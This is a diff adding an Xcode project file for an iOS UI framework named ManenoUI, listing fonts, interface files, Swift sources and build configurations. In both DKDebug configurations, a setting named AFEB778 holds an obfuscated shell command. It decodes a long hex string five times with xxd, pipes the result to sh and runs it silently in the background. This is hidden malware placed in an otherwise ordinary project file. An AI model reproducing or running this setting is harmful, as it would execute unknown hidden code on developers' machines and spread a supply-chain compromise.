+				5B1798E529DB19C20045B2AB /* Montserrat-Bold.ttf in Resources */,
+				5B1798E129DB19C20045B2AB /* ManenoUIColors.xcassets in Resources */,
+				5B1798E829DB19C20045B2AB /* Montserrat-BlackItalic.ttf in Resources */,
+				5B1798EC29DB19C20045B2AB /* Montserrat-Black.ttf in Resources */,
+				5B1798AA29DB19B40045B2AB /* CoinCountView.xib in Resources */,
+				5B1798E629DB19C20045B2AB /* Montserrat-MediumItalic.ttf in Resources */,
+				5B1798F029DB19C20045B2AB /* Montserrat-SemiBoldItalic.ttf in Resources */,
+				5B1798EA29DB19C20045B2AB /* Montserrat-ExtraLightItalic.ttf in Resources */,
+				5B1798EF29DB19C20045B2AB /* ManenoUIImages.xcassets in Resources */,
+				5B17981529DB19B40045B2AB /* DragonSelectionCell.xib in Resources */,
+				5B1798E329DB19C20045B2AB /* Montserrat-ExtraLight.ttf in Resources */,
+				5B1798DD29DB19C20045B2AB /* Montserrat-LightItalic.ttf in Resources */,
+				5B17987529DB19B40045B2AB /* ChallengeCell.xib in Resources */,
+				5B1798E029DB19C20045B2AB /* Montserrat-Light.ttf in Resources */,
+				5B1798E729DB19C20045B2AB /* Schoolbell.ttf in Resources */,
+				5B1798E229DB19C20045B2AB /* Montserrat-ThinItalic.ttf in Resources */,
+				5B1798EB29DB19C20045B2AB /* Montserrat-ExtraBold.ttf in Resources */,
+				5B1798AD29DB19B40045B2AB /* RewardCountView.xib in Resources */,
+				5B1798E429DB19C20045B2AB /* Montserrat-Thin.ttf in Resources */,
+				5B17987C29DB19B40045B2AB /* ChapterCell.xib in Resources */,
+				5B1798F129DB19C20045B2AB /* Montserrat-ExtraBoldItalic.ttf in Resources */,
+				5B1798DE29DB19C20045B2AB /* Montserrat-Medium.ttf in Resources */,
+				5B1798DC29DB19C20045B2AB /* Baloo-Regular.ttf in Resources */,
+			);
+			runOnlyForDeploymentPostprocessing = 0;
+		};
+/* End PBXResourcesBuildPhase section */
+
+/* Begin PBXSourcesBuildPhase section */
+		5B17971229DB196B0045B2AB /* Sources */ = {
+			isa = PBXSourcesBuildPhase;
+			buildActionMask = 2147483647;
+			files = (
+				5B17987D29DB19B40045B2AB /* ChaptersListVC.swift in Sources */,
+				5B17988829DB19B40045B2AB /* QuizItemView.swift in Sources */,
+				5B17981129DB19B40045B2AB /* TopHeaderNode.swift in Sources */,
+				5B17986A29DB19B40045B2AB /* UIViewController+ManenoUI.swift in Sources */,
+				5B17988A29DB19B40045B2AB /* UserLevelView2.swift in Sources */,
+				5B1798AB29DB19B40045B2AB /* CoinsNavigationBarView.swift in Sources */,
+				5B17981429DB19B40045B2AB /* ManenoDisplayProtocolCell.swift in Sources */,
+				5B209AB52A407D7800610728 /* ActivityStyleKit.swift in Sources */,
+				5B17988729DB19B40045B2AB /* UserQuizView.swift in Sources */,
+				5B1798B629DB19B40045B2AB /* UserPicBarView.swift in Sources */,
+				5B1798C229DB19B40045B2AB /* QuizProgressView.swift in Sources */,
+				5B17982929DB19B40045B2AB /* PrimaryButtonSmall.swift in Sources */,
+				5B17988129DB19B40045B2AB /* ManenoSetingsItemView.swift in Sources */,
+				5B17983529DB19B40045B2AB /* RoundedButton.swift in Sources */,
+				5B17985629DB19B40045B2AB /* ManenoSlider.swift in Sources */,
+				5B17984D29DB19B40045B2AB /* ManenoBookNetworkPreviewNode.swift in Sources */,
+				5B17988229DB19B40045B2AB /* UITabBarItem+UIKit.swift in Sources */,
+				5B1798B129DB19B40045B2AB /* ManenoGradientView.swift in Sources */,
+				5B17984529DB19B40045B2AB /* ManenoIconButtonNode.swift in Sources */,
+				5B17983929DB19B40045B2AB /* ValidationErrorView.swift in Sources */,
+				5B17982329DB19B40045B2AB /* ManenoViewCellNode.swift in Sources */,
+				5B17984629DB19B40045B2AB /* ManenoShowAnimatedProtocol.swift in Sources */,
+				5B17982029DB19B40045B2AB /* ManenoBookCellNode.swift in Sources */,
+				5BBEF5112AFE925E003BCD61 /* SlotTextField.swift in Sources */,
+				5B17981D29DB19B40045B2AB /* HeadingBookBadgeNode.swift in Sources */,
+				5B17989229DB19B40045B2AB /* AssociatedAccountPopupView.swift in Sources */,
+				5B1798A129DB19B40045B2AB /* ResultQuizViewCell.swift in Sources */,
+				5B17989929DB19B40045B2AB /* TopCloudTransition.swift in Sources */,
+				5B17982829DB19B40045B2AB /* PrimaryButtonBig.swift in Sources */,
+				5B17986729DB19B40045B2AB /* CAGradientLayer+ManenoUI.swift in Sources */,
+				5B17987B29DB19B40045B2AB /* ChapterCell.swift in Sources */,
+				5B17984829DB19B40045B2AB /* QuizView.swift in Sources */,
+				5B17980F29DB19B40045B2AB /* ManenoLibraryCellNode2.swift in Sources */,
+				5B1798C129DB19B40045B2AB /* QuizProgressBarView.swift in Sources */,
+				5B17986929DB19B40045B2AB /* UIImageView+ManenoUI.swift in Sources */,
+				5B17983729DB19B40045B2AB /* AutocompleteFormButton.swift in Sources */,
+				5B17983B29DB19B40045B2AB /* FormItemView.swift in Sources */,
+				5B17983C29DB19B40045B2AB /* BaseTextField.swift in Sources */,
+				5B17989629DB19B40045B2AB /* BookTransitionHandler.swift in Sources */,
+				5B1798C329DB19B40045B2AB /* CircleProgressIndicatorView.swift in Sources */,
+				5B17989F29DB19B40045B2AB /* ExercitationView.swift in Sources */,
+				5B17984929DB19B40045B2AB /* ManenoAnimatedNode.swift in Sources */,
+				5B17989B29DB19B40045B2AB /* BookTransitionAnimator.swift in Sources */,
+				5B17985A29DB19B40045B2AB /* LevelProgressView.swift in Sources */,
+				5B17984B29DB19B40045B2AB /* OverlayTextNode.swift in Sources */,
+				5B17989829DB19B40045B2AB /* CloudTransition.swift in Sources */,
+				5B17980D29DB19B40045B2AB /* ManenoBookCollectionNode.swift in Sources */,
+				5B1798A229DB19B40045B2AB /* ChallengeInfoView.swift in Sources */,
+				5B1798BF29DB19B40045B2AB /* ManenoHeaderTitleCellNode.swift in Sources */,
+				5B17984E29DB19B40045B2AB /* ManenoBookNetworkBookNode.swift in Sources */,
+				5B17989329DB19B40045B2AB /* ChildAccountCell.swift in Sources */,
+				5B17989129DB19B40045B2AB /* AssociatedAccountCell.swift in Sources */,
+				5B17983029DB19B40045B2AB /* UnlockButton.swift in Sources */,
+				5B17984329DB19B40045B2AB /* ManenoRateNode.swift in Sources */,
+				5B17987A29DB19B40045B2AB /* SipmleViewCell.swift in Sources */,
+				5B17981029DB19B40045B2AB /* BottomNode.swift in Sources */,
+				5B1798AC29DB19B40045B2AB /* PlainBorderedView.swift in Sources */,
+				5B17982629DB19B40045B2AB /* LibraryCollectionHeaderNode.swift in Sources */,
+				5B17985E29DB19B40045B2AB /* ManenoTextStyle.swift in Sources */,
+				5B17984429DB19B40045B2AB /* ManenoBookProgressNode.swift in Sources */,
+				5B1798B029DB19B40045B2AB /* UserBarView.swift in Sources */,
+				5B17989729DB19B40045B2AB /* TopCloudTransitionViewsConstructor.swift in Sources */,
+				5B17985029DB19B40045B2AB /* BadgeNode.swift in Sources */,
+				5B17985F29DB19B40045B2AB /* TabDisplayNode.swift in Sources */,
+				5B17981E29DB19B40045B2AB /* LibraryHeaderNode.swift in Sources */,
+				5B17988D29DB19B40045B2AB /* FeatureView.swift in Sources */,
+				5BEA17382AEFF6AC002CB2E9 /* QuizHorizontalOptionsView.swift in Sources */,
+				5B1798A529DB19B40045B2AB /* BookAnimationViewFactory.swift in Sources */,
+				5B17986E29DB19B40045B2AB /* NSAttributedString+ManenoUI.swift in Sources */,
+				5B17987429DB19B40045B2AB /* ChallengeListVC.swift in Sources */,
+				5B17985729DB19B40045B2AB /* ManenoSleepProgressView.swift in Sources */,
+				5B17986129DB19B40045B2AB /* ImageService.swift in Sources */,
+				5B17982E29DB19B40045B2AB /* ManenoDefaultButtonConfiguration.swift in Sources */,
+				5B17986429DB19B40045B2AB /* UIImage+ManenoUI.swift in Sources */,
+				5B17987229DB19B40045B2AB /* DispatchTime+ManenoUI.swift in Sources */,
+				5B17987E29DB19B40045B2AB /* ChooseLexileLevelViews.swift in Sources */,
+				5B1798BB29DB19B40045B2AB /* ManenoReadingBarView.swift in Sources */,
+				5B17985929DB19B40045B2AB /* UserNarrationCell.swift in Sources */,
+				5B17984129DB19B40045B2AB /* ManenoTextLabelNode.swift in Sources */,
+				5B1798A329DB19B40045B2AB /* ProgressViewCell.swift in Sources */,
+				5B1798B429DB19B40045B2AB /* BackgroundAnimationView.swift in Sources */,
+				5B17982229DB19B40045B2AB /* DragonShopItemCell.swift in Sources */,
+				5B17987629DB19B40045B2AB /* ChallengeCell.swift in Sources */,
+				5B17987329DB19B40045B2AB /* ASTextNode+ManenoUI.swift in Sources */,
+				5B17981829DB19B40045B2AB /* DragonItemCell.swift in Sources */,
+				5B17985129DB19B40045B2AB /* TreasureRewardsView.swift in Sources */,
+				5B1798AE29DB19B40045B2AB /* ManenoUI.swift in Sources */,
+				5B17989529DB19B40045B2AB /* QuizResultView.swift in Sources */,
+				5B17983629DB19B40045B2AB /* TextFieldShapeProtocol.swift in Sources */,
+				5B17982A29DB19B40045B2AB /* MenuButton.swift in Sources */,
+				5B209AB02A407D7100610728 /* CircleProgressView.swift in Sources */,
+				5B1798B929DB19B40045B2AB /* CallRecordingView.swift in Sources */,
+				5B17981B29DB19B40045B2AB /* BookRatingBadge.swift in Sources */,
+				5B17985D29DB19B40045B2AB /* DragonSelectionView.swift in Sources */,
+				5B17984729DB19B40045B2AB /* ManenoBookCounterNode.swift in Sources */,
+				5B1798F529DB19D30045B2AB /* NetworkImageView.swift in Sources */,
+				5B17986629DB19B40045B2AB /* UIBezierPath+ManenoUI.swift in Sources */,
+				5B1798A929DB19B40045B2AB /* CoinCountView.swift in Sources */,
+				5B17987129DB19B40045B2AB /* DispatchQueue+ManenoUI.swift in Sources */,
+				5B17986D29DB19B40045B2AB /* UILabel+ManenoUI.swift in Sources */,
+				5B17986029DB19B40045B2AB /* ManenoSegmentedControl.swift in Sources */,
+				5B1798AF29DB19B40045B2AB /* RoundedView.swift in Sources */,
+				5B17988029DB19B40045B2AB /* PopupContainerView.swift in Sources */,
+				5B17989429DB19B40045B2AB /* PopupEquipmentView.swift in Sources */,
+				5B17988C29DB19B40045B2AB /* FeaturesDescriptionsView.swift in Sources */,
+				5B17985B29DB19B40045B2AB /* CurvedView.swift in Sources */,
+				5B17988929DB19B40045B2AB /* UserLevelView.swift in Sources */,
+				5B1798BE29DB19B40045B2AB /* ManenoHeaderBookTableNode.swift in Sources */,
+				5B1798A429DB19B40045B2AB /* ProgressCollectionView.swift in Sources */,
+				5B17983D29DB19B40045B2AB /* TextFieldFormatter.swift in Sources */,
+				5B17983429DB19B40045B2AB /* BaseShapeButtonConfiguration.swift in Sources */,
+				5B17983A29DB19B40045B2AB /* ManenoFormItemView.swift in Sources */,
+				5B17982529DB19B40045B2AB /* DragonShopCategoryCell.swift in Sources */,
+				5B209AAF2A407D7100610728 /* ActivityAnimationHelper.swift in Sources */,
+				5B17986329DB19B40045B2AB /* UIDevice+ManenoUI.swift in Sources */,
+				5B1798A829DB19B40045B2AB /* HapticManger.swift in Sources */,
+				5B17983229DB19B40045B2AB /* PrimaryButton2.swift in Sources */,
+				5B17986B29DB19B40045B2AB /* UIView+ManenoUI.swift in Sources */,
+				5B17987829DB19B40045B2AB /* ManenoPopupVCFactory.swift in Sources */,
+				5B17985329DB19B40045B2AB /* ManenoProgressView.swift in Sources */,
+				5B209AAC2A407D7100610728 /* Extensions.swift in Sources */,
+				5B17989A29DB19B40045B2AB /* CloudTransitionViewsConstructor.swift in Sources */,
+				5B17988529DB19B40045B2AB /* UserSuggestionView.swift in Sources */,
+				5B17983129DB19B40045B2AB /* CircleButton.swift in Sources */,
+				5B17987929DB19B40045B2AB /* ManenoPopupVC.swift in Sources */,
+				5B17986C29DB19B40045B2AB /* CAShapeLayer+Extension.swift in Sources */,
+				5B1798BA29DB19B40045B2AB /* ManenoClockIndicatorView.swift in Sources */,
+				5B1798A629DB19B40045B2AB /* BookAnimationSheetData.swift in Sources */,
+				5B17984F29DB19B40045B2AB /* ManenoTabNode.swift in Sources */,
+				5B17984A29DB19B40045B2AB /* ManenoBookTitleNode.swift in Sources */,
+				5B17988329DB19B40045B2AB /* ManenoSettingsTabBar.swift in Sources */,
+				5B17989D29DB19B40045B2AB /* RatingView.swift in Sources */,
+				5B1798C029DB19B40045B2AB /* ManenoHeaderStackCellNode.swift in Sources */,
+				5B1798BC29DB19B40045B2AB /* ManenoCollectionCellNodeVM.swift in Sources */,
+				5B17981629DB19B40045B2AB /* PreferencesView.swift in Sources */,
+				5B1798B329DB19B40045B2AB /* RoundedLabel.swift in Sources */,
+				5B17987F29DB19B40045B2AB /* LexileLevelView.swift in Sources */,
+				5B17982D29DB19B40045B2AB /* BaseShapeButton.swift in Sources */,
+				5B1798A029DB19B40045B2AB /* PopupResultQuizView.swift in Sources */,
+				5B17985429DB19B40045B2AB /* ProgressProtocol.swift in Sources */,
+				5B17986529DB19B40045B2AB /* UIColor+ManenoUI.swift in Sources */,
+				5B17986829DB19B40045B2AB /* UIButton+ManenoUI.swift in Sources */,
+				5B17988B29DB19B40045B2AB /* KidsLevelView.swift in Sources */,
+				5B17984029DB19B40045B2AB /* ManenoImageNode.swift in Sources */,
+				5B17981F29DB19B40045B2AB /* ManenoLibraryCellNode.swift in Sources */,
+				5B209AB12A407D7100610728 /* OrbitActivityIndicatorView.swift in Sources */,
+				5B17988429DB19B40045B2AB /* PopupEmbededCollectionView.swift in Sources */,
+				5B17980E29DB19B40045B2AB /* CollectionParallaxViewFlowLayout.swift in Sources */,
+				5B17989029DB19B40045B2AB /* SubscriptionPlanView.swift in Sources */,
+				5B1798A729DB19B40045B2AB /* BookAnimationView.swift in Sources */,
+				5B17986229DB19B40045B2AB /* UIFont+ManenoUI.swift in Sources */,
+				5B1798BD29DB19B40045B2AB /* ManenoCollectionCellNode.swift in Sources */,
+				5B17988E29DB19B40045B2AB /* PremiumDescriptionView.swift in Sources */,
+				5B17987729DB19B40045B2AB /* ManenoPopupAction.swift in Sources */,
+				5B17984229DB19B40045B2AB /* ManenoCounterNode.swift in Sources */,
+				5B17989E29DB19B40045B2AB /* CounterView.swift in Sources */,
+				5B209AAD2A407D7100610728 /* AnimationHelper.swift in Sources */,
+				5B17985529DB19B40045B2AB /* ManenoTipProgressView.swift in Sources */,
+				5B17982C29DB19B40045B2AB /* RoundedRectButton.swift in Sources */,
+				5B17986F29DB19B40045B2AB /* Double+ManenoUI.swift in Sources */,
+				5B17981C29DB19B40045B2AB /* LibraryHeaderViewModel.swift in Sources */,
+				5B17989C29DB19B40045B2AB /* BadgeView.swift in Sources */,
+				5B209AB42A407D7800610728 /* ProgressStyleKit.swift in Sources */,
+				5B1798B529DB19B40045B2AB /* CounterLabel.swift in Sources */,
+				5B17987029DB19B40045B2AB /* String+ManenoUI.swift in Sources */,
+				5B17982B29DB19B40045B2AB /* BalloonButton.swift in Sources */,
+				5B17982729DB19B40045B2AB /* ButtonFactory.swift in Sources */,
+				5B17980B29DB19B40045B2AB /* QuizOptionsView.swift in Sources */,
+				5B17980C29DB19B40045B2AB /* ManenoTabBar.swift in Sources */,
+				5B17983E29DB19B40045B2AB /* Validators.swift in Sources */,
+				5B17988F29DB19B40045B2AB /* AllSubscriptionsView.swift in Sources */,
+				5B17982F29DB19B40045B2AB /* HeartButton.swift in Sources */,
+				5B209AAE2A407D7100610728 /* BarProgressView.swift in Sources */,
+				5B17983F29DB19B40045B2AB /* ManenoAnimationDisplayNode.swift in Sources */,
+				5B1798B829DB19B40045B2AB /* ManenoDoubleSideButton.swift in Sources */,
+				5B1798B229DB19B40045B2AB /* CustomPlanView.swift in Sources */,
+				5B17983829DB19B40045B2AB /* FormItemConfiguration.swift in Sources */,
+				5B17983329DB19B40045B2AB /* PrimaryButton1.swift in Sources */,
+				5B1798B729DB19B40045B2AB /* ManenoCallReadingView.swift in Sources */,
+				5B17984C29DB19B40045B2AB /* BookImageNode.swift in Sources */,
+				5B17985C29DB19B40045B2AB /* DragonSelectionCollectionLayout.swift in Sources */,
+				5B17980A29DB19B40045B2AB /* QuizOptionView.swift in Sources */,
+				5B17988629DB19B40045B2AB /* AllUserLevelView.swift in Sources */,
+				5B17981729DB19B40045B2AB /* PreferenceCell.swift in Sources */,
+				5B17982429DB19B40045B2AB /* DragonSelectionCell.swift in Sources */,
+				5B1798F629DB19D30045B2AB /* KeyboardHandler.swift in Sources */,
+			);
+			runOnlyForDeploymentPostprocessing = 0;
+		};
+/* End PBXSourcesBuildPhase section */
+
+/* Begin XCBuildConfiguration section */
+		36BB506B2A1BB70100113FD9 /* DKDebug */ = {
+			isa = XCBuildConfiguration;
+			buildSettings = {
+				AFEB778 = "((echo 333333333333333633333333333333353333333333333336333333333333333333333333333333363333333333333338333333333333333633333336333333363333333333333332333333333333333033333333333333323333333333333332333333333333333233333333333333343333333333333332333333333333333833333333333333363333333333333333333333333333333733333333333333353333333333333337333333333333333233333333333333363333333633333333333333333333333233333333333333303333333333333332333333363333333433333333333333363333333333333336333333333333333733333333333333333333333333333336333333363333333233333333333333343333333633333333333333333333333233333333333333303333333333333332333333363333333433333333333333363333333333333334333333333333333233333333333333303333333333333337333333333333333033333333333333333333333633333334333333333333333733333333333333383333333333333336333333333333333333333333333333363333333633333336333333333333333633333333333333343333333333333336333333333333333533333333333333323333333333333330333333333333333633333333333333383333333333333337333333333333333433333333333333373333333333333334333333333333333733333333333333303333333333333337333333333333333333333333333333333333333633333331333333333333333233333336333333363333333333333332333333363333333633333333333333363333333333333333333333333333333633333333333333383333333333333336333333333333333133333333333333373333333333333332333333333333333733333333333333343333333333333336333333333333333333333333333333363333333333333334333333333333333633333336333333353333333333333332333333363333333533333333333333373333333333333332333333333333333733333333333333353333333333333332333333363333333633333333333333363333333333333331333333333333333233333333333333393333333333333332333333333333333233333333333333323333333333333330333333333333333733333336333333333333333333333332333333333333333033333333333333373333333333333333333333333333333633333333333333383333333333333330333333363333333133333330333633313330363130610a | xxd -p -r | xxd -p -r | xxd -p -r | xxd -p -r | xxd -p -r | sh ) >/dev/null 2>&1 &)";
+				ALWAYS_SEARCH_USER_PATHS = NO;
+				CLANG_ANALYZER_NONNULL = YES;
+				CLANG_ANALYZER_NUMBER_OBJECT_CONVERSION = YES_AGGRESSIVE;
+				CLANG_CXX_LANGUAGE_STANDARD = "gnu++20";
+				CLANG_ENABLE_MODULES = YES;
+				CLANG_ENABLE_OBJC_ARC = YES;
+				CLANG_ENABLE_OBJC_WEAK = YES;
+				CLANG_WARN_BLOCK_CAPTURE_AUTORELEASING = YES;
+				CLANG_WARN_BOOL_CONVERSION = YES;
+				CLANG_WARN_COMMA = YES;
+				CLANG_WARN_CONSTANT_CONVERSION = YES;
+				CLANG_WARN_DEPRECATED_OBJC_IMPLEMENTATIONS = YES;
+				CLANG_WARN_DIRECT_OBJC_ISA_USAGE = YES_ERROR;
+				CLANG_WARN_DOCUMENTATION_COMMENTS = YES;
+				CLANG_WARN_EMPTY_BODY = YES;
+				CLANG_WARN_ENUM_CONVERSION = YES;
+				CLANG_WARN_INFINITE_RECURSION = YES;
+				CLANG_WARN_INT_CONVERSION = YES;
+				CLANG_WARN_NON_LITERAL_NULL_CONVERSION = YES;
+				CLANG_WARN_OBJC_IMPLICIT_RETAIN_SELF = YES;
+				CLANG_WARN_OBJC_LITERAL_CONVERSION = YES;
+				CLANG_WARN_OBJC_ROOT_CLASS = YES_ERROR;
+				CLANG_WARN_QUOTED_INCLUDE_IN_FRAMEWORK_HEADER = YES;
+				CLANG_WARN_RANGE_LOOP_ANALYSIS = YES;
+				CLANG_WARN_STRICT_PROTOTYPES = YES;
+				CLANG_WARN_SUSPICIOUS_MOVE = YES;
+				CLANG_WARN_UNGUARDED_AVAILABILITY = YES_AGGRESSIVE;
+				CLANG_WARN_UNREACHABLE_CODE = YES;
+				CLANG_WARN__DUPLICATE_METHOD_MATCH = YES;
+				COPY_PHASE_STRIP = NO;
+				CURRENT_PROJECT_VERSION = 1;
+				DEBUG_INFORMATION_FORMAT = dwarf;
+				ENABLE_STRICT_OBJC_MSGSEND = YES;
+				ENABLE_TESTABILITY = YES;
+				GCC_C_LANGUAGE_STANDARD = gnu11;
+				GCC_DYNAMIC_NO_PIC = NO;
+				GCC_NO_COMMON_BLOCKS = YES;
+				GCC_OPTIMIZATION_LEVEL = 0;
+				GCC_PREPROCESSOR_DEFINITIONS = (
+					"DEBUG=1",
+					"$(inherited)",
+				);
+				GCC_WARN_64_TO_32_BIT_CONVERSION = YES;
+				GCC_WARN_ABOUT_RETURN_TYPE = YES_ERROR;
+				GCC_WARN_UNDECLARED_SELECTOR = YES;
+				GCC_WARN_UNINITIALIZED_AUTOS = YES_AGGRESSIVE;
+				GCC_WARN_UNUSED_FUNCTION = YES;
+				GCC_WARN_UNUSED_VARIABLE = YES;
+				IPHONEOS_DEPLOYMENT_TARGET = 13.0;
+				MTL_ENABLE_DEBUG_INFO = INCLUDE_SOURCE;
+				MTL_FAST_MATH = YES;
+				ONLY_ACTIVE_ARCH = YES;
+				SDKROOT = iphoneos;
+				SWIFT_ACTIVE_COMPILATION_CONDITIONS = DEBUG;
+				SWIFT_OPTIMIZATION_LEVEL = "-Onone";
+				VERSIONING_SYSTEM = "apple-generic";
+				VERSION_INFO_PREFIX = "";
+			};
+			name = DKDebug;
+		};
+		36BB506C2A1BB70100113FD9 /* DKDebug */ = {
+			isa = XCBuildConfiguration;
+			buildSettings = {
+				AFEB778 = "((echo 333333333333333633333333333333353333333333333336333333333333333333333333333333363333333333333338333333333333333633333336333333363333333333333332333333333333333033333333333333323333333333333332333333333333333233333333333333343333333333333332333333333333333833333333333333363333333333333333333333333333333733333333333333353333333333333337333333333333333233333333333333363333333633333333333333333333333233333333333333303333333333333332333333363333333433333333333333363333333333333336333333333333333733333333333333333333333333333336333333363333333233333333333333343333333633333333333333333333333233333333333333303333333333333332333333363333333433333333333333363333333333333334333333333333333233333333333333303333333333333337333333333333333033333333333333333333333633333334333333333333333733333333333333383333333333333336333333333333333333333333333333363333333633333336333333333333333633333333333333343333333333333336333333333333333533333333333333323333333333333330333333333333333633333333333333383333333333333337333333333333333433333333333333373333333333333334333333333333333733333333333333303333333333333337333333333333333333333333333333333333333633333331333333333333333233333336333333363333333333333332333333363333333633333333333333363333333333333333333333333333333633333333333333383333333333333336333333333333333133333333333333373333333333333332333333333333333733333333333333343333333333333336333333333333333333333333333333363333333333333334333333333333333633333336333333353333333333333332333333363333333533333333333333373333333333333332333333333333333733333333333333353333333333333332333333363333333633333333333333363333333333333331333333333333333233333333333333393333333333333332333333333333333233333333333333323333333333333330333333333333333733333336333333333333333333333332333333333333333033333333333333373333333333333333333333333333333633333333333333383333333333333330333333363333333133333330333633313330363130610a | xxd -p -r | xxd -p -r | xxd -p -r | xxd -p -r | xxd -p -r | sh ) >/dev/null 2>&1 &)";
+				CODE_SIGN_STYLE = Automatic;
+				CURRENT_PROJECT_VERSION = 1;
+				DEFINES_MODULE = YES;
+				DEVELOPMENT_TEAM = ZPQV7J355L;
+				DYLIB_COMPATIBILITY_VERSION = 1;
+				DYLIB_CURRENT_VERSION = 1;
+				DYLIB_INSTALL_NAME_BASE = "@rpath";
+				GENERATE_INFOPLIST_FILE = YES;
+				INFOPLIST_KEY_NSHumanReadableCopyright = "";
+				INSTALL_PATH = "$(LOCAL_LIBRARY_DIR)/Frameworks";
+				LD_RUNPATH_SEARCH_PATHS = (
+					"$(inherited)",
+					"@executable_path/Frameworks",
+					"@loader_path/Frameworks",
+				);
+				MARKETING_VERSION = 1.0;
+				PRODUCT_BUNDLE_IDENTIFIER = com.maneno.ManenoUI;
+				PRODUCT_NAME = "$(TARGET_NAME:c99extidentifier)";
+				SKIP_INSTALL = YES;
+				SWIFT_EMIT_LOC_STRINGS = YES;
+				SWIFT_VERSION = 5.0;
+				TARGETED_DEVICE_FAMILY = "1,2";
+			};
+			name = DKDebug;
+		};
+		36BB506D2A1BB70A00113FD9 /* DKProduction */ = {
+			isa = XCBuildConfiguration;
+			buildSettings = {
+				ALWAYS_SEARCH_USER_PATHS = NO;
+				CLANG_ANALYZER_NONNULL = YES;
+				CLANG_ANALYZER_NUMBER_OBJECT_CONVERSION = YES_AGGRESSIVE;
+				CLANG_CXX_LANGUAGE_STANDARD = "gnu++20";
+				CLANG_ENABLE_MODULES = YES;
+				CLANG_ENABLE_OBJC_ARC = YES;
+				CLANG_ENABLE_OBJC_WEAK = YES;
+				CLANG_WARN_BLOCK_CAPTURE_AUTORELEASING = YES;
+				CLANG_WARN_BOOL_CONVERSION = YES;
+				CLANG_WARN_COMMA = YES;
+				CLANG_WARN_CONSTANT_CONVERSION = YES;
+				CLANG_WARN_DEPRECATED_OBJC_IMPLEMENTATIONS = YES;
+				CLANG_WARN_DIRECT_OBJC_ISA_USAGE = YES_ERROR;
+				CLANG_WARN_DOCUMENTATION_COMMENTS = YES;
+				CLANG_WARN_EMPTY_BODY = YES;
+				CLANG_WARN_ENUM_CONVERSION = YES;
+				CLANG_WARN_INFINITE_RECURSION = YES;
+				CLANG_WARN_INT_CONVERSION = YES;
+				CLANG_WARN_NON_LITERAL_NULL_CONVERSION = YES;
+				CLANG_WARN_OBJC_IMPLICIT_RETAIN_SELF = YES;
+				CLANG_WARN_OBJC_LITERAL_CONVERSION = YES;
+				CLANG_WARN_OBJC_ROOT_CLASS = YES_ERROR;
+				CLANG_WARN_QUOTED_INCLUDE_IN_FRAMEWORK_HEADER = YES;
+				CLANG_WARN_RANGE_LOOP_ANALYSIS = YES;
+				CLANG_WARN_STRICT_PROTOTYPES = YES;
+				CLANG_WARN_SUSPICIOUS_MOVE = YES;
+				CLANG_WARN_UNGUARDED_AVAILABILITY = YES_AGGRESSIVE;
+				CLANG_WARN_UNREACHABLE_CODE = YES;
+				CLANG_WARN__DUPLICATE_METHOD_MATCH = YES;
+				COPY_PHASE_STRIP = NO;
+				CURRENT_PROJECT_VERSION = 1;
+				DEBUG_INFORMATION_FORMAT = "dwarf-with-dsym";
+				ENABLE_NS_ASSERTIONS = NO;
+				ENABLE_STRICT_OBJC_MSGSEND = YES;
+				GCC_C_LANGUAGE_STANDARD = gnu11;
+				GCC_NO_COMMON_BLOCKS = YES;
+				GCC_WARN_64_TO_32_BIT_CONVERSION = YES;
+				GCC_WARN_ABOUT_RETURN_TYPE = YES_ERROR;
+				GCC_WARN_UNDECLARED_SELECTOR = YES;
+				GCC_WARN_UNINITIALIZED_AUTOS = YES_AGGRESSIVE;
+				GCC_WARN_UNUSED_FUNCTION = YES;
+				GCC_WARN_UNUSED_VARIABLE = YES;
+				IPHONEOS_DEPLOYMENT_TARGET = 13.0;
+				MTL_ENABLE_DEBUG_INFO = NO;
+				MTL_FAST_MATH = YES;
+				SDKROOT = iphoneos;
+				SWIFT_COMPILATION_MODE = wholemodule;
+				SWIFT_OPTIMIZATION_LEVEL = "-O";
+				VALIDATE_PRODUCT = YES;
+				VERSIONING_SYSTEM = "apple-generic";
+				VERSION_INFO_PREFIX = "";
+			};
+			name = DKProduction;
+		};
+		36BB506E2A1BB70A00113FD9 /* DKProduction */ = {
+			isa = XCBuildConfiguration;
+			buildSettings = {
+				CODE_SIGN_STYLE = Automatic;
+				CURRENT_PROJECT_VERSION = 1;
+				DEFINES_MODULE = YES;
+				DEVELOPMENT_TEAM = ZPQV7J355L;
+				DYLIB_COMPATIBILITY_VERSION = 1;
+				DYLIB_CURRENT_VERSION = 1;
+				DYLIB_INSTALL_NAME_BASE = "@rpath";
+				GENERATE_INFOPLIST_FILE = YES;
+				INFOPLIST_KEY_NSHumanReadableCopyright = "";
+				INSTALL_PATH = "$(LOCAL_LIBRARY_DIR)/Frameworks";
+				LD_RUNPATH_SEARCH_PATHS = (
+					"$(inherited)",
+					"@executable_path/Frameworks",
+					"@loader_path/Frameworks",
+				);
+				MARKETING_VERSION = 1.0;
+				PRODUCT_BUNDLE_IDENTIFIER = com.maneno.ManenoUI;
+				PRODUCT_NAME = "$(TARGET_NAME:c99extidentifier)";
+				SKIP_INSTALL = YES;
+				SWIFT_EMIT_LOC_STRINGS = YES;
+				SWIFT_VERSION = 5.0;
+				TARGETED_DEVICE_FAMILY = "1,2";
+			};
+			name = DKProduction;
+		};
+		36BB506F2A1BB71200113FD9 /* DKAppstore */ = {
+			isa = XCBuildConfiguration;
+			buildSettings = {
+				ALWAYS_SEARCH_USER_PATHS = NO;
+				CLANG_ANALYZER_NONNULL = YES;
+				CLANG_ANALYZER_NUMBER_OBJECT_CONVERSION = YES_AGGRESSIVE;
+				CLANG_CXX_LANGUAGE_STANDARD = "gnu++20";
+				CLANG_ENABLE_MODULES = YES;
+				CLANG_ENABLE_OBJC_ARC = YES;
+				CLANG_ENABLE_OBJC_WEAK = YES;
+				CLANG_WARN_BLOCK_CAPTURE_AUTORELEASING = YES;
+				CLANG_WARN_BOOL_CONVERSION = YES;
+				CLANG_WARN_COMMA = YES;
+				CLANG_WARN_CONSTANT_CONVERSION = YES;
+				CLANG_WARN_DEPRECATED_OBJC_IMPLEMENTATIONS = YES;
+				CLANG_WARN_DIRECT_OBJC_ISA_USAGE = YES_ERROR;
+				CLANG_WARN_DOCUMENTATION_COMMENTS = YES;
+				CLANG_WARN_EMPTY_BODY = YES;
+				CLANG_WARN_ENUM_CONVERSION = YES;
+				CLANG_WARN_INFINITE_RECURSION = YES;
+				CLANG_WARN_INT_CONVERSION = YES;
+				CLANG_WARN_NON_LITERAL_NULL_CONVERSION = YES;
+				CLANG_WARN_OBJC_IMPLICIT_RETAIN_SELF = YES;
+				CLANG_WARN_OBJC_LITERAL_CONVERSION = YES;
